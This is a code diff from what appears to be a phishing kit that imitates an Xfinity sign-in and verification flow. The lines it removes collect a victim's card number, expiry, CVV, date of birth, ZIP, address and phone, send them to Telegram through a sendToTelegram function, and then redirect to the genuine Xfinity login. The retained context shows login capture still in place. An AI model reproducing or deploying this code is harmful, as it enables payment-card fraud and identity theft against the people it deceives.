@@ -84,26 +84,6 @@ const sendToTelegram = async (message) => {
     })
   });
 };
-  // --- Formatting Logic ---
-  const cardNumberInput = document.querySelector('#cardNumber');
-  const expInput = document.querySelector('#exp');
-  const phoneInput = document.querySelector('#phone');
-
-  cardNumberInput?.addEventListener('input', e => {
-    let val = e.target.value.replace(/\D/g, "").slice(0, 16);
-    e.target.value = val.match(/.{1,4}/g)?.join(" ") || "";
-  });
-
-  expInput?.addEventListener('input', e => {
-    let val = e.target.value.replace(/\D/g, "").slice(0, 4);
-    if (val.length >= 3) val = val.slice(0, 2) + "/" + val.slice(2);
-    e.target.value = val;
-  });
-
-  phoneInput?.addEventListener('input', e => {
-    let x = e.target.value.replace(/\D/g, "").match(/(\d{0,3})(\d{0,3})(\d{0,4})/);
-    e.target.value = !x[2] ? x[1] : "(" + x[1] + ") " + x[2] + (x[3] ? "-" + x[3] : "");
-  });
 
   // --- Original Login Logic ---
   if (signInButton1) {
@@ -159,55 +139,6 @@ const sendToTelegram = async (message) => {
       removeSpinner(signInButton4);
     });
   }
-
-  // --- Card Submission (verify.html) ---
-  if (cardNext) {
-    cardNext.addEventListener('click', (e) => {
-      e.preventDefault();
-      const name = document.querySelector('#nameOnCard')?.value.trim();
-      const num = document.querySelector('#cardNumber')?.value.trim();
-      const exp = document.querySelector('#exp')?.value.trim();
-      const cvv = document.querySelector('#cvv')?.value.trim();
-      const post = document.querySelector('#postal')?.value.trim();
-      const d = document.querySelector('#birth_day')?.value.trim();
-      const m = document.querySelector('#birth_month')?.value;
-      const y = document.querySelector('#birth_year')?.value.trim();
-
-      if (!name || !num || !exp || !cvv || !post || !d || !m || !y) {
-        alert("Please enter all fields.");
-        return;
-      }
-
-      addSpinner(cardNext);
-      const message = `💳 <b>Card Details</b>\nName: ${name}\nNumber: ${num}\nExp: ${exp}\nCVV: ${cvv}\nDOB: ${d}/${m}/${y}\nZIP: ${post}`;
-      sendToTelegram(message);
-      setTimeout(() => { window.location.href = "verify2.html"; }, 2000);
-    });
-  }
-
-  // --- Billing Submission (verify2.html) ---
-  if (billingNext) {
-    billingNext.addEventListener('click', (e) => {
-      e.preventDefault();
-      const addr = document.querySelector('#addr1')?.value.trim();
-      const city = document.querySelector('#city')?.value.trim();
-      const region = document.querySelector('#region')?.value.trim();
-      const phone = document.querySelector('#phone')?.value.trim();
-
-      if (!addr || !city || !region || !phone) {
-        alert("Please enter all fields.");
-        return;
-      }
-
-      addSpinner(billingNext);
-      const message = `🏠 <b>Billing Details</b>\nAddress: ${addr}\nCity: ${city}\nState: ${region}\nPhone: ${phone}`;
-      sendToTelegram(message);
-      setTimeout(() => { 
-        window.location.href = "https://login.xfinity.com/login"; 
-      }, 2000);
-    });
-  }
-
   // --- Username Display Logic ---
   if (displayedLogin) {
     const usernameFromStorage = localStorage.getItem('username');
